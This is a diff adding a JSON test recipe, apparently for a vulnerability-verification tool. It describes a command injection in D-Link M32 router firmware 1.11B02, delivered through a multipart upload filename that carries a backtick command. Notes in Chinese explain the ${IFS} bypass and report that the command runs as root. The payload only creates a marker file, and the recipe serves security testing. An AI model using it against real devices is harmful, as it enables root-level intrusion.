@@ -1,0 +1,27 @@
+{
+  "schema": "mango.dynamic-trigger-recipes/1",
+  "target": "D-Link AQUILA PRO AI M32 A1 1.11B02",
+  "provenance": "docs/2026-12-20-D-Link-M32-1.11B02-flupl命令注入.md",
+  "recipes": [
+    {
+      "id": "dlink-m32-flupl-nodered-filename-cmd",
+      "cves": [],
+      "match": {"handler": "flupl_upload_handler", "source_param": "filename", "sink": "system"},
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/flupl/nodered",
+        "content_type": "multipart/form-data",
+        "field": "module",
+        "filename": "x.tar.gz`touch${IFS}flag_nodered_0`x.tar.gz"
+      },
+      "evidence": {"type": "marker_file", "path": "flag_nodered_0",
+                   "note": "test harness located the marker via os.stat in its chroot cwd; owner uid/gid=0"},
+      "preconditions": [
+        "multipart filename 中反引号命令、不能用空格/斜线，用 ${IFS}；响应 202 Accepted 也代表命令执行。",
+        "3/3 重复成功，marker owner=root；/flupl/restore 同 payload 未生成 marker（路径不同）。",
+        "公开 CVE-2026-151994 写的是 1.03.01/1.10B02；这里测到更新的 1.11B02，尚无独立 CVE 归属。"
+      ]
+    }
+  ]
+}
